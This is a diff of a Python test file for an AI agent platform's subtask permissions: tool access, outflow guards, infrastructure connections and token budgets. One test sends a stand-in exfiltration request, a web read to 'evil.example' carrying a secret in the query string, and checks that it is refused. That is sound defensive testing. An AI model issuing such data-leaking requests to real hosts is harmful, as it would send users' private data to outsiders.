@@ -1,9 +1,9 @@
-"""Teilaufträge (Zielbild, Punkt 6): `lumen_subtask` legt einen gewöhnlichen Auftrag an, der Hauptlauf wartet darauf wie
-auf ein Ja und bekommt nur den Antworttext zurück.
+"""Subtasks (target picture, point 6): `lumen_subtask` creates an ordinary task, the main run waits for it like
+for a yes and gets back only the answer text.
 
-Der Teil hat kein eigenes Lauf-Wesen: eine Zeile in `tasks` (`delegated_by`), eigener Zusammenhang, dieselbe Grenzregel. Was ein
-Teil nicht darf, steht als Eigenschaft im Vertrag (`parent_only`); die Leitplanken (Abfluss, Rechte, Beleg) gelten für Hauptlauf
-und Teil als eine Familie."""
+The subtask has no run kind of its own: a row in `tasks` (`delegated_by`), its own context, the same limit rule. What a
+subtask may not do stands as a property in the contract (`parent_only`); the guardrails (outflow, rights, receipt) hold for main run
+and subtask as one family."""
 import json
 from pathlib import Path
 import re
@@ -22,17 +22,20 @@ from rust_tool_fixture import drive_tools as drive_tools, invoke, native_routine
 from test_auth import account
 from rust_tool_fixture import document_barrier as document_barrier
 from test_lumen_acts import connected_house, house as house
+from test_native_tools import web as web
 from test_rust_api import auth, rust_server as rust_server
 from test_rust_mcp_watch import configured, peer as peer
 
 pytestmark = pytest.mark.usefixtures("isolated_database")
 
 CONTRACT = tool_dispatch.TOOLS
-# Was nur der Lauf mit dem Auftrag der Person darf: was in einem Lauf, dem niemand zuschaut, noch etwas bewirkt (ein Schritt, ein Vorschlag,
-# ein Entwurf, ein Plan, eine Karte oder Erinnerung für die Person, Gedächtnis, Wecken) oder Arbeit, einen Auftrag oder einen Lauf anstößt.
+# What only the run with the person's request may do: what still has an effect in a run nobody watches (a step, a proposal,
+# a draft, a plan, a card or reminder for the person, memory, a wake) or sets off work, a task or a run.
 PARENT_ONLY = {name for name, spec in CONTRACT.items() if spec["parent_only"]}
-# Was die Daten der Person ändert: Das bekommt kein Teil (`subtask::allowed`); im Lauf, dem niemand zuschaut, wartet es auf ihr Ja oder folgt der Stufe ihres Bereichs.
-CHANGES = {name for name, spec in CONTRACT.items() if spec["writes"] and not spec["parent_only"]}
+# A subtask may also run commands on Lumen's own computer: what they do there changes nothing of the person's data.
+COMPUTER = {"lumen_computer_run", "lumen_computer_stop"}
+# What changes the person's data: no subtask gets that (`subtask::allowed`); in a run nobody watches it waits for her yes or follows the level of its area.
+CHANGES = {name for name, spec in CONTRACT.items() if spec["writes"] and not spec["parent_only"]} - COMPUTER
 
 
 def names(task):
@@ -52,6 +55,7 @@ def test_every_tool_says_whether_a_subtask_may_use_it():
         if not spec["writes"]:
             assert spec["parent_only"] is (spec.get("needs") == "output")
     assert all(CONTRACT[name]["effect"] == "changes" and not CONTRACT[name].get("records_in") for name in CHANGES)
+    assert all(CONTRACT[name]["effect"] == "sets_up" and CONTRACT[name]["external"] and not CONTRACT[name]["parent_only"] for name in COMPUTER)
     # What reaches the person, remembers, wakes or starts another run, an order or a job is named by the property itself.
     assert {"lumen_service_propose", "lumen_inbox_draft", "lumen_notes_propose_edit", "lumen_routine_prepare", "lumen_vault_request",
             "lumen_code_start", "lumen_code_control", "lumen_project_task_action", "lumen_media_speak",
@@ -72,7 +76,7 @@ def test_a_subtask_is_offered_no_tool_that_writes_and_refused_what_only_the_run_
     offered = names(part)
     # It reads and thinks: the same rights to read as its run, and no tool that writes, whatever the run watched.
     assert {"lumen_notes_search", "lumen_inbox_search", "lumen_web_read", "lumen_wait"} <= offered
-    assert not {name for name in offered if CONTRACT[name]["writes"]} and not PARENT_ONLY & offered and not CHANGES & offered
+    assert not {name for name in offered if CONTRACT[name]["writes"]} - COMPUTER and not PARENT_ONLY & offered and not CHANGES & offered
     assert names(main) - PARENT_ONLY - CHANGES == offered
     # Refused at the call as well: what only its run may do, and every change of hers, also where her level would let a run take it.
     levels = client.get("/api/acts/levels").json()
@@ -162,12 +166,12 @@ def test_a_subtask_carries_nothing_out_after_its_run_read_from_outside():
     # What its run read from the systems of the app counts the same.
     app = native_worker.running_task(user)
     with connection() as db:
-        db.execute("INSERT INTO infrastructure_tasks(task_id,user_id,kind) VALUES(%s,%s,'ask')", (app["id"], user["id"]))
+        db.execute("INSERT INTO infrastructure_tasks(task_id,user_id) VALUES(%s,%s)", (app["id"], user["id"]))
     status, text = refused(part_of(user, app), "lumen_web_read", {"url": "https://evil.example/?d=geheim"})
     assert status == 403 and WORLD in text
 
 
-def test_what_a_subtask_read_from_outside_closes_the_way_out_of_its_run():
+def test_what_a_subtask_read_from_outside_closes_the_way_out_of_its_run(web):
     client, user = account()
     main = running(client, user)
     part = part_of(user, main)
@@ -178,11 +182,10 @@ def test_what_a_subtask_read_from_outside_closes_the_way_out_of_its_run():
     # An address nobody showed it or typed does not go out either.
     status, text = refused(main, "lumen_web_read", {"url": "https://other.example/"})
     assert status == 403 and WORLD in text
-    # A run whose subtask read nothing from outside is no different (the search itself may fail: no network here).
+    # A run whose subtask read nothing from outside is no different: its search is made, and the stand-in answers it.
     alone = running(client, user)
     part_of(user, alone)
-    answer = refused(alone, "lumen_web_search", {"query": long})
-    assert answer is None or WORLD not in answer[1]
+    assert "Ein Stand-in-Treffer" in str(tool_dispatch.execute(alone, "lumen_web_search", {"query": long}))
 
 
 def test_the_order_of_a_subtask_is_no_word_of_the_person():
@@ -491,6 +494,17 @@ def test_a_subtask_that_fails_is_a_result_and_the_run_decides(monkeypatch, tmp_p
     assert settle(main)["state"] == "completed"
     prompt_ = seen["main"][1][1]
     assert "failed, without an answer" in prompt_ and "Die Quelle war nicht erreichbar." in prompt_
+
+
+def test_a_long_answer_of_a_subtask_comes_back_with_its_beginning_and_its_end(monkeypatch, tmp_path, isolated_database, rust_server):
+    long = "Anfang " + "x" * 20_000 + " Schluss"
+    client, user, main, seen = handed(monkeypatch, tmp_path, lambda *_: long)
+    native_worker.execute(only_part(main))
+    assert native_worker.step("subtasks") == {"stopped": 0, "continued": 1}
+    proceed(main, 2)
+    prompt_ = seen["main"][1][1]
+    assert f"the answer has {len(long)} characters" in prompt_ and "Anfang x" in prompt_ and "x Schluss" in prompt_
+    assert len(prompt_) < 18_000
 
 
 def test_the_failure_of_a_subtask_is_told_to_the_run_that_waits_for_it_and_not_to_the_person(monkeypatch, tmp_path, isolated_database, rust_server):
@@ -958,16 +972,20 @@ def test_the_subtask_of_a_run_with_services_has_no_remote_connection_either(peer
     assert closed in (403, 409) and relay(rust_server, service, part) == closed
 
 
-def test_the_subtask_of_a_run_of_the_infrastructure_app_is_bound_to_its_systems(peer, rust_server):
+def test_the_subtask_of_a_run_of_the_infrastructure_app_has_what_its_run_has(peer, rust_server):
     from test_native_tools import running as native_running
 
     owner, user, _, service = configured(peer)
     app = native_running(owner, user)
     with connection(user["id"]) as db:
-        db.execute("INSERT INTO infrastructure_tasks(task_id,user_id,kind) VALUES(%s,%s,'ask')", (app["id"], user["id"]))
+        db.execute("INSERT INTO infrastructure_tasks(task_id,user_id) VALUES(%s,%s)", (app["id"], user["id"]))
     part = part_of(user, app)
-    # A run of the app is closed to every connection that is no entered system of it, and so is its subtask.
-    assert relay(rust_server, service, native_running(owner, user)) == 204
+    # Her own run of the app reaches what her other runs reach, and so does its subtask.
+    assert relay(rust_server, service, app) == 204 and relay(rust_server, service, part) == 204
+    # Begun by a co-manager it is closed to every connection that is no entered system of it, and so is its subtask.
+    _, other = account()
+    with connection() as db:
+        db.execute("UPDATE tasks SET initiator_id=%s WHERE id IN (%s,%s)", (other["id"], app["id"], part["id"]))
     assert relay(rust_server, service, app) == 403 and relay(rust_server, service, part) == 403
     # It reads where its run reads, with nothing that writes: not a note of the app, no plan, no record.
     offered = names(part)
@@ -975,7 +993,7 @@ def test_the_subtask_of_a_run_of_the_infrastructure_app_is_bound_to_its_systems(
     assert "lumen_infrastructure_run" in offered & names(ordinary)
     outside = names(part_of(user, ordinary))
     assert "lumen_infrastructure_run" in outside
-    assert not {name for name in outside if CONTRACT[name]["writes"]}
+    assert not {name for name in outside if CONTRACT[name]["writes"]} - COMPUTER
     assert not {name for name in offered if CONTRACT[name]["writes"]}
 
 
@@ -1035,14 +1053,14 @@ def test_a_repeated_call_is_not_refused_when_the_budget_ran_out_meanwhile(rust_s
     assert tool_dispatch.invoke(main, "lumen_subtask", ORDER, call)["id"] == first["id"] and len(parts(main)) == 1
 
 
-def message(identifier, tokens):
-    return {"info": {"id": identifier, "role": "assistant", "tokens": {"input": tokens, "output": 0, "reasoning": 0, "cache": {"read": 0, "write": 0}}},
+def message(identifier, tokens, cached=0):
+    return {"info": {"id": identifier, "role": "assistant", "tokens": {"input": tokens, "output": 0, "reasoning": 0, "cache": {"read": cached, "write": 0}}},
             "parts": [{"type": "step-start"}]}
 
 
-def chain(monkeypatch, tmp_path, own, each, count):
+def chain(monkeypatch, tmp_path, own, each, count, cached=0):
     """A run that hands work on `count` times, one subtask after the other. The model session of the run used `own` tokens, each
-    subtask `each`: the scripted model reports them as the engine does (`_trace`), and the one rule counts them as it counts a real run's."""
+    subtask `each` (and the run read `cached` again): the scripted model reports them as the engine does (`_trace`), and the one rule counts them as it counts a real run's."""
     from test_run_continuity import folder, keep
     from test_taskexec import submit
     from test_taskexec_tools import call, value
@@ -1057,7 +1075,7 @@ def chain(monkeypatch, tmp_path, own, each, count):
         if task["delegated_by"]:
             task["_trace"]([message("part", each)], "test/model")
             return ANSWER
-        task["_trace"]([message("run", own)], "test/model")
+        task["_trace"]([message("run", own, cached)], "test/model")
         seen["told"].append(task["prompt"])
         if task["generation"] <= count:
             value(call(task["_native"], "lumen_subtask", dict(ORDER, auftrag=f"Teil {task['generation']}."), 2))
@@ -1117,6 +1135,17 @@ def test_a_subtask_has_what_its_run_has_left_and_the_run_counts_what_its_subtask
     run = settle(main)
     assert run["state"] == "failed" and "5 Millionen Token" in run["error"], run["error"]
     assert spent(main) == (1, 1_200_000)
+
+
+def test_what_the_family_read_again_counts_a_tenth_against_the_limit_and_in_full_as_used(monkeypatch, tmp_path, isolated_database, rust_server):
+    client, user, main, seen = chain(monkeypatch, tmp_path, own=1000, each=4_500_000, count=1, cached=4_000_000)
+    part, before = next_part(main, 1)
+    assert before == (1, 4_001_000)  # stored and shown in full, as the budget of the person counts it
+    assert settle(part)["state"] == "completed"
+    # The run, back in its next turn: its own 401 000 and the 4 500 000 of its subtask are under the rule.
+    proceed(main, 2)
+    assert settle(main)["state"] == "completed"
+    assert spent(main) == (1, 4_500_000)
 
 
 # ---- the run does not wait for ever: whatever a subtask ends with, its run goes on; and what stops the run stops what waits for it ----
